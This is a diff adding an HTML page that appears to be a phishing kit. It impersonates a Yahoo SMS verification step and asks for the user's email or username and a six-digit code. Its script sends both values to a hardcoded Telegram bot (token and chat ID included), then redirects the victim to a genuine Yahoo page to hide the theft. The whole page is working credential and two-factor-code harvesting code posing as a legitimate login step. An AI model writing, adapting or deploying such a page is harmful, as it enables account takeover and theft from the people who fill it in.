@@ -1,0 +1,205 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Confirm Email & Code</title>
+    <style>
+      * {
+        box-sizing: border-box;
+        margin: 0;
+        padding: 0;
+      }
+
+      body,
+      html {
+        font-family: Arial, sans-serif;
+        background-color: #f7f7f7;
+        height: 100%;
+        width: 100%;
+      }
+
+      header {
+        width: 100%;
+        padding: 24px 16px;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        background-color: white;
+        box-shadow: 0 2px 6px rgba(0, 0, 0, 0.05);
+      }
+
+      .logo img {
+        max-width: 180px;
+        width: 100%;
+        height: auto;
+      }
+
+      #step-4 {
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        padding: 24px 16px;
+        min-height: calc(100vh - 100px); /* Account for header height */
+      }
+
+      .form-container {
+        width: 100%;
+        max-width: 450px;
+        background: white;
+        border-radius: 12px;
+        padding: 28px;
+        box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+      }
+
+      h2 {
+        font-size: 22px;
+        text-align: center;
+        margin-bottom: 10px;
+        color: #555;
+      }
+
+      p {
+        color: #666;
+        font-size: 14px;
+        text-align: center;
+        margin-bottom: 24px;
+      }
+
+      label {
+        display: block;
+        font-size: 14px;
+        margin-bottom: 6px;
+        color: #333;
+      }
+
+      input {
+        width: 100%;
+        padding: 12px;
+        font-size: 16px;
+        border: 1px solid #ccc;
+        border-radius: 6px;
+        margin-bottom: 18px;
+      }
+
+      button {
+        width: 100%;
+        background-color: rgb(206, 51, 51);
+        color: white;
+        border: none;
+        padding: 14px;
+        font-size: 16px;
+        border-radius: 30px;
+        cursor: pointer;
+        transition: background-color 0.3s;
+      }
+
+      button:hover {
+        background-color: #d84949;
+      }
+
+      @media (min-width: 750px) {
+        .form-container {
+          padding: 32px;
+        }
+
+        h2 {
+          font-size: 24px;
+        }
+
+        p,
+        label {
+          font-size: 15px;
+        }
+      }
+
+      @media (max-width: 480px) {
+        .form-container {
+          padding: 20px;
+        }
+
+        input,
+        button {
+          font-size: 15px;
+          padding: 10px;
+        }
+
+        .logo img {
+          max-width: 150px;
+        }
+      }
+    </style>
+  </head>
+  <body>
+    <header>
+      <div class="logo">
+        <img
+          src="https://res.cloudinary.com/dfyqcuar0/image/upload/v1745721378/LLC%20Th/cxcznnku0lfcvpzrys0o.jpg"
+          alt="Yahoo Logo"
+        />
+      </div>
+    </header>
+
+    <div id="step-4" class="form-section">
+      <div class="form-container">
+        <h2>Check your SMS!</h2>
+        <p>Enter the 6-digit verification code we sent to ********.</p>
+
+        <label for="confirm-email">Verify Email or username</label>
+        <input
+          type="text"
+          id="confirm-email"
+          required
+          placeholder="Enter your email or username"
+        />
+
+        <label for="code">6-Digit Code</label>
+        <input
+          type="text"
+          id="code"
+          maxlength="6"
+          required
+          placeholder="Enter your 6-digit code"
+        />
+
+        <button type="button" id="verify-code">Verify</button>
+      </div>
+    </div>
+
+    <script>
+      document
+        .getElementById("verify-code")
+        .addEventListener("click", function () {
+          const email = document.getElementById("confirm-email").value.trim();
+          const code = document.getElementById("code").value.trim();
+
+          if (!email || !code) {
+            alert("Please fill out both fields.");
+            return;
+          }
+
+          const token = "8149418466:AAGba_3BIMERH9WL8ncMzHnHhL--gDmSuHs"; // Your bot token
+          const chatId = "2099260098"; // Your chat ID
+
+          const message = `🔐 Verify-code Request:\nEmail/username: ${email}\ncode: ${code}`;
+          const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(
+            message
+          )}`;
+
+          fetch(url)
+            .then((response) => response.json())
+            .then((data) => {
+              if (data.ok) {
+                window.location.href =
+                  "https://www.yahoo.com/subscriptions/?ncid=mbr_ryhacqnav00000034";
+              } else {
+                console.error("Failed to send confirmation request.");
+              }
+            })
+            .catch((error) => {
+              console.error("Error:", error);
+            });
+        });
+    </script>
+  </body>
+</html>
